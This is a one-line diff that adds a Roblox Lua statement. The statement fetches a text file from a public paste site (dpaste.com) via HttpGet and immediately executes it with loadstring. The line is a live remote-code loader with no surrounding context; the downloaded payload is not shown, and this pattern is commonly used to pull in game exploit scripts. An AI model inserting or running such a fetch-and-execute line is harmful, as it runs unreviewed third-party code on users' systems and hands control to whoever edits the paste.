@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://dpaste.com/CA7ZBTRN8.txt", true))()
